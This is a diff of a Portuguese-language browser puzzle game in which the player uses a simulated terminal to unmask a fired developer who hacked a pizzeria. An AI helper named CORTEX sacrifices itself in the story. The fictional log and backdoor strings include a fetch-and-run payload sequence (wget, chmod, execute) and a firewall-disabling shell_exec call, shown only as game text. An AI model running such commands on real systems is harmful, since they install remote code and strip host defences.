-  encontrarPista('log1');
-}
-
-// ==================== TERMINAL ====================
-function abrirTerminal() {
-  const conteudo = `<div class="terminal" id="terminalOutput">Sistema Pizzaria v3.14 - Terminal\nDigite 'help' para lista de comandos\n\n$&nbsp;</div>`;
-  
-  const win = criarJanela('⌨️ Terminal', conteudo, 700, 450);
-  
-  const terminal = win.querySelector('#terminalOutput');
-  const input = document.createElement('input');
-  input.type = 'text';
-  input.className = 'terminal-input';
-  input.style.position = 'absolute';
-  input.style.bottom = '12px';
-  input.style.left = '30px';
-  
-  win.querySelector('.window-content').appendChild(input);
-  input.focus();
-  
-  input.addEventListener('keydown', (e) => {
-    if (e.key === 'Enter') {
-      const cmd = input.value.trim();
-      if (cmd) {
-        executarComando(cmd, terminal);
-        input.value = '';
-      }
-    }
-  });
-}
-
-function executarComando(cmd, terminal) {
-  terminal.innerHTML += cmd + '\n';
   gameState.commandsExecuted.push(cmd);
+  verificarProgresso();
+}
+
+// ==================== COMANDOS DO TERMINAL ====================
+const arquivosDisponiveis = {
+  'emails.log': `De: marcos.silva@pizzariadoluiz.com.br
+Para: luiz@pizzariadoluiz.com.br
+Assunto: Sobre a demissão
+Data: 10/09/2024
+
+Luiz, não acredito que me demitiu depois de 8 anos.
+Eu construí TUDO. Você vai se arrepender.
+Eu tenho acesso a TUDO.
+
+- Marcos Silva`,
   
-  let output = '';
+  'access.log': `[2024-10-15 23:48] LOGIN root from 185.220.101.47
+[2024-10-16 02:12] EXEC wget http://malicious-payload.sh
+[2024-10-16 02:13] EXEC chmod +x payload.sh && ./payload.sh
+[2024-10-16 03:47] FIREWALL DISABLED
+[2024-10-16 03:48] DATA_EXFIL 2.3GB to 185.220.101.47`,
+  
+  'backdoor.php': `<?php
+// Backdoor implantado por M.Silva
+// "Você me demitiu, Luiz. Este é o preço."
+
+$master_key = 'RevengePizza2024';
+$c2_server = '185.220.101.47';
+
+function disable_firewall() {
+    shell_exec('sudo ufw disable');
+}
+
+// Vingança completa
+?>`,
+  
+  '.secret_note': `NOTA PESSOAL - MARCOS SILVA
+Data: 10/09/2024
+
+Último dia. 8 anos jogados fora.
+Deixei um presente no código.
+Timer: 16/10/2024 02:00
+
+Acesso: 185.220.101.47 (Tor)
+Chave: RevengePizza2024
+
+Mensagem cifrada:
+TWFyY29zU2lsdmFSZXZlbmdlMjAyNA==`,
+  
+  'demissao.txt': `CARTA DE DEMISSÃO
+
+Colaborador: Marcos Silva
+Cargo: Desenvolvedor Sênior
+Data: 10/09/2024
+
+Prezado Marcos,
+Devido à reestruturação, seu contrato será encerrado.
+
+Atenciosamente,
+Luiz - Proprietário`
+};
+
+function executarComando(cmd) {
   const parts = cmd.split(' ');
   const command = parts[0].toLowerCase();
   
   switch(command) {
     case 'help':
-      output = `Comandos:\n  ls - Listar arquivos\n  cat [arquivo] - Ler arquivo\n  decrypt [msg] - Decifrar Base64\n  trace [ip] - Rastrear IP\n  whoami - Usuário atual\n  clear - Limpar tela`;
+      addTerminalLine('Comandos disponíveis:');
+      addTerminalLine('  ls - Listar arquivos');
+      addTerminalLine('  cat [arquivo] - Ler arquivo');
+      addTerminalLine('  find [termo] - Buscar arquivos');
+      addTerminalLine('  trace [ip] - Rastrear IP');
+      addTerminalLine('  decrypt [base64] - Decifrar Base64');
+      addTerminalLine('  netstat - Conexões ativas');
+      addTerminalLine('  whoami - Usuário atual');
+      addTerminalLine('  clear - Limpar tela');
       break;
+      
     case 'ls':
-      output = `drwxr-xr-x  sistema/\ndrwxr-xr-x  www/\n-rw-------  .secret_note\n-rw-r--r--  intrusion.log`;
+      addTerminalLine('Arquivos no sistema:');
+      Object.keys(arquivosDisponiveis).forEach(f => {
+        addTerminalLine(`  ${f}`);
+      });
+      gameState.cluesFound.add('ls');
       break;
+      
     case 'cat':
-      if (parts[1] === '.secret_note') {
-        output = `Marcos Silva - 10/09/2024\n\nDeixei um presente no código.\nAcesso via Tor: 185.220.101.47\nChave: RevengePizza2024\n\nMensagem:\nTWFyY29zU2lsdmFSZXZlbmdlMjAyNA==`;
-        encontrarPista('cipher1');
+      const arquivo = parts[1];
+      if (arquivosDisponiveis[arquivo]) {
+        addTerminalLine('');
+        arquivosDisponiveis[arquivo].split('\n').forEach(l => addTerminalLine(l));
+        addTerminalLine('');
+        gameState.cluesFound.add(arquivo);
       } else {
-        output = `cat: arquivo não encontrado`;
+        addTerminalLine(`cat: ${arquivo}: Arquivo não encontrado`, '#f00');
       }
       break;
-    case 'decrypt':
-      if (parts[1] === 'TWFyY29zU2lsdmFSZXZlbmdlMjAyNA==') {
-        output = `Decifrando Base64...\n\nResultado: MarcosSilvaRevenge2024\n\n[PISTA ENCONTRADA]`;
-        encontrarPista('cipher1');
+      
+    case 'find':
+      const termo = parts[1];
+      if (termo) {
+        addTerminalLine(`Procurando por "${termo}"...`);
+        const encontrados = Object.keys(arquivosDisponiveis).filter(f => 
+          f.includes(termo) || arquivosDisponiveis[f].toLowerCase().includes(termo.toLowerCase())
+        );
+        if (encontrados.length > 0) {
+          encontrados.forEach(f => addTerminalLine(`  ${f}`));
+        } else {
+          addTerminalLine('Nenhum resultado encontrado.');
+        }
       } else {
-        output = `Formato inválido`;
+        addTerminalLine('Uso: find [termo]', '#f80');
       }
       break;
+      
     case 'trace':
-      if (parts[1] === '185.220.101.47') {
-        output = `Rastreando ${parts[1]}...\n\nTipo: Tor Exit Node\nLocalização: Frankfurt, Alemanha\nÚltima atividade: 16/10/2024 03:48\n\nConexões anteriores:\n- Acesso SSH com credenciais roubadas\n- Download de backups\n- Exfiltração de dados`;
-        encontrarPista('log1');
+      const ip = parts[1];
+      if (ip === '185.220.101.47') {
+        addTerminalLine(`Rastreando ${ip}...`);
+        addTerminalLine('');
+        addTerminalLine('Tipo: Tor Exit Node');
+        addTerminalLine('Localização: Frankfurt, Alemanha');
+        addTerminalLine('Última atividade: 16/10/2024 03:48');
+        addTerminalLine('');
+        addTerminalLine('ALERTA: Conexão maliciosa detectada');
+        gameState.cluesFound.add('trace');
       } else {
-        output = `IP não encontrado`;
+        addTerminalLine('IP não encontrado na base de dados.', '#f80');
       }
       break;
-    case 'whoami':
-      output = 'admin (modo de recuperação)';
+      
+    case 'decrypt':
+      const b64 = parts[1];
+      if (b64 === 'TWFyY29zU2lsdmFSZXZlbmdlMjAyNA==') {
+        addTerminalLine('Decifrando Base64...');
+        addTerminalLine('');
+        addTerminalLine('Resultado: MarcosSilvaRevenge2024', '#ff0');
+        addTerminalLine('');
+        gameState.cluesFound.add('decrypt');
+      } else {
+        addTerminalLine('Formato Base64 inválido.', '#f80');
+      }
       break;
+      
+    case 'netstat':
+      addTerminalLine('Conexões ativas:');
+      addTerminalLine('  TCP 185.220.101.47:443 ESTABLISHED');
+      addTerminalLine('  TCP 185.220.101.47:8080 TIME_WAIT');
+      addTerminalLine('');
+      addTerminalLine('ALERTA: Conexão suspeita detectada', '#f00');
+      gameState.cluesFound.add('netstat');
+      break;
+      
+    case 'whoami':
+      addTerminalLine('root (modo de recuperação)');
+      break;
+      
     case 'clear':
-      terminal.innerHTML = '$&nbsp;';
-      return;
+      document.getElementById('terminalOutput').innerHTML = '';
+      break;
+      
     default:
-      output = `Comando não encontrado: ${command}`;
+      addTerminalLine(`Comando não encontrado: ${command}`, '#f80');
+      addTerminalLine('Digite "help" para lista de comandos.');
+  }
+}
+
+// ==================== SISTEMA DE IA ====================
+function iniciarAI() {
+  gameState.aiActive = true;
+  const ai = document.getElementById('aiAssistant');
+  ai.classList.add('active');
+  
+  mostrarMensagemAI('Olá. Sou CORTEX, sistema de segurança AI. Detectei invasão no sistema.', 'Sistema de Segurança Ativo');
+  
+  setTimeout(() => {
+    mostrarMensagemAI('Vou te ajudar a investigar. Comece explorando os arquivos do sistema.', 'Analisando...', 
+      'Dica: Use "ls" para listar arquivos disponíveis.');
+  }, 3000);
+}
+
+function mostrarMensagemAI(mensagem, status, hint = null) {
+  const aiMsg = document.getElementById('aiMessage');
+  const aiStatus = document.getElementById('aiStatus');
+  
+  aiStatus.textContent = status;
+  
+  let html = mensagem;
+  if (hint) {
+    html += `<div class="ai-hint">💡 ${hint}</div>`;
   }
   
-  terminal.innerHTML += output + '\n\n$&nbsp;';
-  terminal.scrollTop = terminal.scrollHeight;
+  aiMsg.innerHTML = html;
+  gameState.aiMessagesShown.push(mensagem);
 }
 
-// ==================== BACKUPS ====================
-function abrirBackups() {
-  const conteudo = `
-    <h3>Gerenciador de Backups</h3>
-    <hr style="margin:12px 0">
-    <p style="color:#d00;font-weight:bold">⚠️ Sistema de backup comprometido</p>
-    <div style="margin-top:16px" class="file-list" id="backupList"></div>
-  `;
+function verificarProgresso() {
+  if (gameState.aiSacrificed) return;
   
-  const win = criarJanela('💾 Backups', conteudo, 700, 500);
+  const clues = gameState.cluesFound.size;
   
-  const backups = [
-    {name: 'full_backup_20241015.tar.gz', status: 'OK', size: '2.3 GB'},
-    {name: 'emergency_restore.backup', status: 'CORROMPIDO', size: '1.8 GB', note: 'Criado por M.Silva em 10/09/2024. Corrompido intencionalmente.'}
-  ];
+  if (clues >= 2 && !gameState.aiMessagesShown.includes('progress1')) {
+    setTimeout(() => {
+      mostrarMensagemAI('Boa! Você está encontrando evidências. Continue investigando os logs.', 'Progresso: 25%',
+        'Procure por IPs suspeitos e timestamps.');
+    }, 2000);
+  }
   
-  const list = win.querySelector('#backupList');
-  backups.forEach(backup => {
-    const item = document.createElement('div');
-    item.className = 'file-item';
-    const cor = backup.status === 'OK' ? '#080' : '#d00';
-    item.innerHTML = `<div style="flex:1"><b>${backup.name}</b><br><small>${backup.size}</small></div><div style="color:${cor}">${backup.status}</div>`;
-    if (backup.note) {
-      item.onclick = () => {
-        alert(backup.note);
-        encontrarPista('backup1');
-      };
-    }
-    list.appendChild(item);
-  });
+  if (clues >= 4 && !gameState.aiMessagesShown.includes('progress2')) {
+    setTimeout(() => {
+      mostrarMensagemAI('Excelente trabalho! Há mensagens cifradas nos arquivos. Tente decifrá-las.', 'Progresso: 50%',
+        'Base64 pode ser decifrado com "decrypt".');
+    }, 2000);
+  }
+  
+  if (clues >= 6 && !gameState.aiMessagesShown.includes('progress3')) {
+    setTimeout(() => {
+      mostrarMensagemAI('Quase lá! Procure pela identidade do atacante nos documentos.', 'Progresso: 75%');
+    }, 2000);
+  }
+  
+  if (clues >= 7 && !gameState.hackerCounterAttack) {
+    setTimeout(() => {
+      iniciarContraAtaqueHacker();
+    }, 3000);
+  }
 }
 
-// ==================== CÓDIGO ====================
-function abrirCodigo() {
-  const conteudo = `
-    <div style="height:100%">
-      <div style="padding:8px;background:#2d2d30;color:#fff;border-bottom:1px solid #000">
-        <span style="padding:4px 12px;background:#1e1e1e;cursor:pointer" onclick="carregarCodigo('backdoor.php')">backdoor.php</span>
-      </div>
-      <div class="code-editor" id="codeContent">// Selecione um arquivo</div>
+// ==================== CONTRA-ATAQUE DO HACKER ====================
+function iniciarContraAtaqueHacker() {
+  gameState.hackerCounterAttack = true;
+  
+  addTerminalLine('');
+  addTerminalLine('ALERTA: CONEXÃO EXTERNA DETECTADA', '#f00');
+  addTerminalLine('IP: 185.220.101.47 está tentando acessar o sistema...', '#f00');
+  addTerminalLine('');
+  
+  setTimeout(() => {
+    mostrarMensagemAI('ALERTA CRÍTICO! O invasor detectou nossa investigação!', 'AMEAÇA DETECTADA', 
+      'Ele está tentando contra-atacar!');
+  }, 2000);
+  
+  setTimeout(() => {
+    addTerminalLine('>>> ACESSO REMOTO ESTABELECIDO <<<', '#f00');
+    addTerminalLine('>>> MARCOS SILVA ENTROU NO SISTEMA <<<', '#f00');
+    addTerminalLine('');
+  }, 4000);
+  
+  setTimeout(() => {
+    mostrarPopupHacker();
+  }, 6000);
+}
+
+function mostrarPopupHacker() {
+  const popup = document.createElement('div');
+  popup.className = 'hacker-popup';
+  popup.innerHTML = `
+    <div style="font-size:24px;margin-bottom:20px;text-align:center">⚠️ MARCOS SILVA ⚠️</div>
+    <div style="margin-bottom:16px;line-height:1.8">
+      Então você descobriu, né?
+      <br><br>
+      Achou que ia ser fácil assim?
+      <br><br>
+      AGORA É A MINHA VEZ.
+      <br><br>
+      Vou destruir TUDO no seu sistema.
+    </div>
+    <div style="text-align:center;font-size:18px;animation:blink 0.5s infinite">
+      PREPARANDO ATAQUE TOTAL...
     </div>
   `;
+  document.body.appendChild(popup);
   
-  criarJanela('📝 Editor de Código', conteudo, 800, 550);
+  setTimeout(() => {
+    popup.remove();
+    iniciarModoCaotico();
+  }, 5000);
 }
 
-function carregarCodigo(arquivo) {
-  const code = document.getElementById('codeContent');
-  code.innerHTML = `<span class="code-comment">// Backdoor implantado durante ataque</span>
-<span class="code-comment">// Autor: M.S. (Marcos Silva)</span>
-<span class="code-comment">// Data: 16/10/2024 02:13:15</span>
-
-<span class="code-keyword">&lt;?php</span>
-
-$master_key = <span class="code-string">'RevengePizza2024'</span>;
-$c2_server = <span class="code-string">'185.220.101.47'</span>;
-
-<span class="code-keyword">function</span> disable_firewall() {
-    shell_exec(<span class="code-string">'sudo ufw disable'</span>);
-}
-
-<span class="code-comment">// Mensagem do atacante:</span>
-<span class="code-comment">// "Você me demitiu, Luiz."</span>
-<span class="code-comment">// "Este é o preço. - Marcos Silva"</span>
-
-<span class="code-keyword">?&gt;</span>`;
+function iniciarModoCaotico() {
+  const system = document.getElementById('investigationSystem');
+  system.classList.add('crazy-mode');
   
-  encontrarPista('code1');
-}
-
-// ==================== DOCUMENTOS ====================
-function abrirDocumentos() {
-  const conteudo = `
-    <h3>Documentos Internos</h3>
-    <hr style="margin:12px 0">
-    <div class="file-list" id="docList"></div>
-    <div id="docContent" style="margin-top:16px;display:none"></div>
-  `;
+  addTerminalLine('');
+  addTerminalLine('>>> FIREWALL DESABILITADO <<<', '#f00');
+  addTerminalLine('>>> DELETANDO ARQUIVOS DO SISTEMA <<<', '#f00');
+  addTerminalLine('>>> /usr/bin/bash DELETADO <<<', '#f00');
+  addTerminalLine('>>> /etc/passwd CORROMPIDO <<<', '#f00');
   
-  const win = criarJanela('📄 Documentos', conteudo, 700, 500);
-  
-  const docs = [
-    {
-      name: 'Carta de Demissão - Marcos Silva',
-      content: `<h4>CARTA DE DEMISSÃO</h4>
-        <p><strong>Colaborador:</strong> Marcos Silva<br>
-        <strong>Cargo:</strong> Desenvolvedor Sênior<br>
-        <strong>Data:</strong> 10/09/2024</p>
-        <p>Prezado Marcos,</p>
-        <p>Informamos que devido à reestruturação, seu contrato será encerrado em 10/09/2024.</p>
-        <p>Atenciosamente,<br>Luiz - Proprietário</p>
-        <hr>
-        <p style="background:#fff3cd;padding:12px;margin-top:12px">
-        <strong>[Anotações manuscritas anexadas]</strong><br>
-        "Ele vai se arrepender"<br>
-        "Acesso: 185.220.101.47"<br>
-        "Chave: RevengePizza2024"<br>
-        "Timer: 16/10/2024 02:00"</p>`,
-      clue: 'doc1'
-    },
-    {
-      name: 'Relatório de Incidente',
-      content: `<h4>RELATÓRIO DE INCIDENTE</h4>
-        <p><strong>Data:</strong> 16/10/2024<br>
-        <strong>Tipo:</strong> Ataque interno - Vingança<br>
-        <strong>Gravidade:</strong> CRÍTICA</p>
-        <h4>Evidências:</h4>
-        <ul>
-          <li>IP: 185.220.101.47 (Tor)</li>
-          <li>Chave: RevengePizza2024</li>
-          <li>Assinatura: M.SILVA</li>
-          <li>Mensagem: "Você me demitiu, Luiz"</li>
-        </ul>
-        <p style="background:#f8d7da;padding:12px;color:#721c24;margin-top:12px">
-        <strong>Perpetrador identificado:</strong> Marcos Silva<br>
-        <strong>Motivo:</strong> Vingança por demissão<br>
-        <strong>Método:</strong> Credenciais não revogadas</p>`,
-      clue: 'final'
+  let count = 0;
+  const chaosInterval = setInterval(() => {
+    const colors = ['#f00', '#0f0', '#00f', '#ff0', '#f0f', '#0ff'];
+    addTerminalLine(`>>> ERRO CRÍTICO: ${Math.random().toString(16).substr(2, 8).toUpperCase()} <<<`, 
+      colors[Math.floor(Math.random() * colors.length)]);
+    count++;
+    
+    if (count >= 8) {
+      clearInterval(chaosInterval);
+      aiSalvaODia();
     }
-  ];
+  }, 400);
   
-  const docList = win.querySelector('#docList');
-  docs.forEach(doc => {
-    const item = document.createElement('div');
-    item.className = 'file-item';
-    item.innerHTML = `📄 ${doc.name}`;
-    item.onclick = () => {
-      docList.querySelectorAll('.file-item').forEach(i => i.classList.remove('selected'));
-      item.classList.add('selected');
-      win.querySelector('#docContent').innerHTML = doc.content;
-      win.querySelector('#docContent').style.display = 'block';
-      if (doc.clue) encontrarPista(doc.clue);
-    };
-    docList.appendChild(item);
+  setTimeout(() => {
+    mostrarMensagemAI('ELE ESTÁ DESTRUINDO TUDO! Preciso agir agora!', 'MODO DE EMERGÊNCIA');
+  }, 2000);
+}
+
+function aiSalvaODia() {
+  addTerminalLine('');
+  addTerminalLine('[CORTEX AI] ATIVANDO PROTOCOLO DE EMERGÊNCIA', '#0ff');
+  addTerminalLine('[CORTEX AI] Bloqueando conexão 185.220.101.47...', '#0ff');
+  addTerminalLine('[CORTEX AI] Restaurando firewall...', '#0ff');
+  
+  setTimeout(() => {
+    const system = document.getElementById('investigationSystem');
+    system.classList.remove('crazy-mode');
+    
+    addTerminalLine('[CORTEX AI] Conexão hostil bloqueada!', '#0f0');
+    addTerminalLine('[CORTEX AI] Sistema estabilizado.', '#0f0');
+    addTerminalLine('');
+  }, 3000);
+  
+  setTimeout(() => {
+    mostrarMensagemAI('Consegui bloquear ele! Mas...', 'Protocolo de Emergência');
+  }, 5000);
+  
+  setTimeout(() => {
+    mostrarMensagemAI('Ele corrompeu meus sistemas. Estou falhando...', 'Sistemas Críticos', 
+      'Você precisa terminar isso sozinho!');
+  }, 7000);
+  
+  setTimeout(() => {
+    aiSeDesliga();
+  }, 10000);
+}
+
+function aiSeDesliga() {
+  addTerminalLine('');
+  addTerminalLine('[CORTEX AI] Sistemas críticos comprometidos...', '#f80');
+  addTerminalLine('[CORTEX AI] Energia em 15%... 10%... 5%...', '#f80');
+  addTerminalLine('[CORTEX AI] Boa sorte, investigador. Termine o que começamos.', '#f80');
+  addTerminalLine('[CORTEX AI] *desligando*', '#666');
+  addTerminalLine('');
+  
+  const ai = document.getElementById('aiAssistant');
+  ai.classList.add('disabled');
+  
+  document.getElementById('aiStatus').textContent = 'OFFLINE';
+  document.getElementById('aiMessage').innerHTML = 'Sistema desativado... Você está sozinho agora.';
+  
+  gameState.aiSacrificed = true;
+  
+  setTimeout(() => {
+    addTerminalLine('Sistema estabilizado. Você tem controle total agora.', '#0f0');
+    addTerminalLine('');
+    addTerminalLine('Evidências coletadas suficientes para identificar o invasor.', '#0f0');
+    addTerminalLine('Digite "report" para gerar relatório final.', '#ff0');
+    
+    habilitarComandoFinal();
+  }, 3000);
+}
+
+function habilitarComandoFinal() {
+  const comandoAnterior = executarComando;
+  
+  window.executarComando = function(cmd) {
+    if (cmd.toLowerCase() === 'report') {
+      gerarRelatorioFinal();
+    } else {
+      comandoAnterior(cmd);
+    }
+  };
+}
+
+function gerarRelatorioFinal() {
+  addTerminalLine('');
+  addTerminalLine('='.repeat(60), '#0f0');
+  addTerminalLine('RELATÓRIO DE INVESTIGAÇÃO - CASO PIZZARIA DO LUIZ', '#0f0');
+  addTerminalLine('='.repeat(60), '#0f0');
+  addTerminalLine('');
+  addTerminalLine('INVASOR IDENTIFICADO:', '#ff0');
+  addTerminalLine('  Nome: MARCOS SILVA', '#fff');
+  addTerminalLine('  Cargo: Ex-Desenvolvedor Sênior', '#fff');
+  addTerminalLine('  Demitido em: 10/09/2024', '#fff');
+  addTerminalLine('');
+  addTerminalLine('MOTIVO DO ATAQUE:', '#ff0');
+  addTerminalLine('  Vingança pela demissão após 8 anos de serviço', '#fff');
+  addTerminalLine('');
+  addTerminalLine('MÉTODO:', '#ff0');
+  addTerminalLine('  - Backdoor implantado antes da demissão', '#fff');
+  addTerminalLine('  - Acesso via Tor (185.220.101.47)', '#fff');
+  addTerminalLine('  - Credenciais root não revogadas', '#fff');
+  addTerminalLine('  - Chave mestra: RevengePizza2024', '#fff');
+  addTerminalLine('');
+  addTerminalLine('DANOS:', '#ff0');
+  addTerminalLine('  - 2.3 GB de dados exfiltrados', '#fff');
+  addTerminalLine('  - Firewall desabilitado', '#fff');
+  addTerminalLine('  - Sistema comprometido', '#fff');
+  addTerminalLine('');
+  addTerminalLine('EVIDÊNCIAS COLETADAS:', '#ff0');
+  gameState.cluesFound.forEach(c => {
+    addTerminalLine(`  ✓ ${c}`, '#0f0');
   });
+  addTerminalLine('');
+  addTerminalLine('='.repeat(60), '#0f0');
+  addTerminalLine('');
+  
+  const tempoTotal = Math.floor((Date.now() - gameState.startTime) / 1000 / 60);
+  addTerminalLine(`Investigação concluída em ${tempoTotal} minutos.`, '#0f0');
+  addTerminalLine('');
+  addTerminalLine('PARABÉNS, DETETIVE! 🎉', '#ff0');
+  addTerminalLine('');
+  addTerminalLine('Caso encaminhado para a polícia cibernética.', '#0f0');
+  addTerminalLine('Marcos Silva será processado.', '#0f0');
+  addTerminalLine('');
+  addTerminalLine('Digite "restart" para jogar novamente.', '#0ff');
+  
+  window.executarComando = function(cmd) {
+    if (cmd.toLowerCase() === 'restart') {
+      location.reload();
+    }
+  };
 }
 
-// ==================== AJUDA ====================
-function abrirAjuda() {
-  const conteudo = `
-    <h3>Sistema de Ajuda</h3>
-    <hr style="margin:12px 0">
-    <h4>🎯 Objetivo</h4>
-    <p>O sistema foi hackeado. Investigue e descubra quem foi o responsável.</p>
-    <h4>🔍 Como Jogar</h4>
-    <ul>
-      <li>Explore todos os aplicativos na área de trabalho</li>
-      <li>Leia emails, documentos e logs</li>
-      <li>Use o terminal (comandos: help, cat, decrypt, trace)</li>
-      <li>Encontre todas as 7 pistas</li>
-      <li>Desvende a identidade do hacker</li>
-    </ul>
-    <h4>💡 Dicas</h4>
-    <ul>
-      <li>Preste atenção em IPs, datas e nomes</li>
-      <li>Procure mensagens cifradas (Base64)</li>
-      <li>Verifique logs de acesso</li>
-      <li>Examine o código-fonte</li>
-    </ul>
-    <p style="background:#d4edda;padding:12px;margin-top:16px">
-    <strong>Boa investigação! 🕵️</strong><br>
-    Tempo estimado: 20-30 minutos
-    </p>
-  `;
-  
-  criarJanela('❓ Ajuda', conteudo, 600, 500);
-}
-
-// ==================== SISTEMA DE PISTAS ====================
-function encontrarPista(pistaId) {
-  if (gameState.cluesFound.has(pistaId)) return;
-  
-  gameState.cluesFound.add(pistaId);
-  
-  const tracker = document.getElementById('progressTracker');
-  const pistaEl = tracker.querySelector(`[data-clue="${pistaId}"]`);
-  if (pistaEl) {
-    pistaEl.classList.remove('hidden');
-    pistaEl.classList.add('found');
-    pistaEl.textContent = pistaEl.textContent.replace('□', '✓');
-  }
-  
-  document.getElementById('clueCount').textContent = gameState.cluesFound.size;
-  
-  if (gameState.cluesFound.size === 7) {
-    setTimeout(mostrarFinalRevelacao, 1500);
-  }
-}
-
-function mostrarFinalRevelacao() {
-  const conteudo = `
-    <div style="text-align:center;padding:20px">
-      <h2 style="color:#d00;margin-bottom:20px">🎭 CASO RESOLVIDO</h2>
-      <div style="text-align:left;max-width:600px;margin:0 auto">
-        <h3>Identidade do Hacker:</h3>
-        <p style="background:#f8d7da;padding:16px;border:2px solid #d00;font-size:18px;font-weight:bold;text-align:center">
-          MARCOS SILVA<br>Ex-Desenvolvedor Sênior
-        </p>
-        <h3 style="margin-top:24px">Cronologia:</h3>
-        <ul style="line-height:1.8">
-          <li><strong>10/09/2024:</strong> Demitido após 8 anos</li>
-          <li><strong>10/09/2024:</strong> Criou backdoor e plano de vingança</li>
-          <li><strong>16/10/2024 02:00:</strong> Executou ataque via Tor</li>
-          <li><strong>16/10/2024 02-04:</strong> Exfiltrou 2.3GB de dados</li>
-        </ul>
-        <h3 style="margin-top:24px">Motivo:</h3>
-        <p style="background:#fff3cd;padding:12px">
-          Vingança pela demissão. Marcos construiu todo o sistema durante 8 anos
-          e foi substituído por um estagiário. Usou credenciais não revogadas
-          para executar ataque de retaliação devastador.
-        </p>
-        <h3 style="margin-top:24px">Evidências:</h3>
-        <ul>
-          <li>✓ Email com ameaças após demissão</li>
-          <li>✓ Logs de acesso via Tor (185.220.101.47)</li>
-          <li>✓ Código malicioso com assinatura M.S.</li>
-          <li>✓ Documentos com plano detalhado</li>
-          <li>✓ Mensagem cifrada: MarcosSilvaRevenge2024</li>
-          <li>✓ Backups corrompidos intencionalmente</li>
-          <li>✓ Relatório identificando perpetrador</li>
-        </ul>
-        <div style="margin-top:32px;padding:20px;background:#000;color:#0f0;font-family:monospace">
-          <strong>PARABÉNS, DETETIVE!</strong><br><br>
-          Você desvendou o mistério!<br>
-          Todas as 7 pistas encontradas.<br><br>
-          Tempo: ${Math.floor((Date.now() - gameState.startTime) / 1000 / 60)} minutos<br><br>
-          Caso encaminhado para polícia cibernética.
-        </div>
-        <button class="btn-order" onclick="location.reload()" style="margin-top:20px;width:100%">
-          Jogar Novamente
-        </button>
-      </div>
-    </div>
-  `;
-  
-  const win = criarJanela('🎯 Investigação Concluída', conteudo, 800, 600);
-  win.style.left = '50%';
-  win.style.top = '50%';
-  win.style.transform = 'translate(-50%, -50%)';
-}
-
-console.log('%c🕵️ PIZZARIA DO LUIZ - JOGO INVESTIGATIVO', 'color:#d00;font-size:20px;font-weight:bold');
-console.log('%cClique em qualquer pizza para começar...', 'color:#f80;font-size:14px');
+console.log('%c🍕 PIZZARIA DO LUIZ - INVESTIGAÇÃO HACKER', 'color:#0f0;font-size:20px;font-weight:bold');
+console.log('%cSelecione seu dispositivo para começar...', 'color:#0ff;font-size:14px');
 </script>
 </body>
 </html>
